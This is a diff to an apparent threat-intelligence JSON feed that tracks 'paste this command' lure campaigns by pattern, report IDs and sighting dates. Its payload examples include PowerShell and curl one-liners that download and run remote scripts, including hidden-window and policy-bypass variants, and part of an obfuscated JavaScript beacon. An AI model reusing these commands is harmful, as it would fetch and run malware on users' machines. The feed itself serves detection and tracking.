@@ -385,9 +385,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 45,
+    "ReportCount": 46,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-08T08:53:42.210000+00:00",
+    "LastSeen": "2026-12-08T09:20:01.552000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -433,7 +433,8 @@
       "cmxeaa5tl04u90omlnlbdtxss",
       "cmxeac8j404wh0omloc05bek7",
       "cmxecj0oq05270omlf0iwnv9x",
-      "cmxegplz005im0oml37l3lxco"
+      "cmxegplz005im0oml37l3lxco",
+      "cmxehngmv05sm0oml3psqwtb3"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
@@ -812,6 +813,32 @@
     ],
     "PayloadExamples": [
       "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
+    ]
+  },
+  {
+    "Pattern": "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('<URL>')\" Press Win + R Ctrl + V...",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T09:04:37.075000+00:00",
+    "LastSeen": "2026-12-08T09:04:37.075000+00:00",
+    "ReportIds": [
+      "cmxeh3n9805l80omlgqdh3z3n"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('https://securefileproof[.]date/xcv/loader.ps1')\" Press Win + R Ctrl + V..."
+    ]
+  },
+  {
+    "Pattern": "powershell -w hidden -ep bypass -c $url='<URL>'; iex (iwr $url -UseBasicParsing).Content",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-08T09:03:37.368000+00:00",
+    "LastSeen": "2026-12-08T09:03:37.368000+00:00",
+    "ReportIds": [
+      "cmxeh2d9105kj0omlosdul43k"
+    ],
+    "PayloadExamples": [
+      "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content"
     ]
   }
 ]
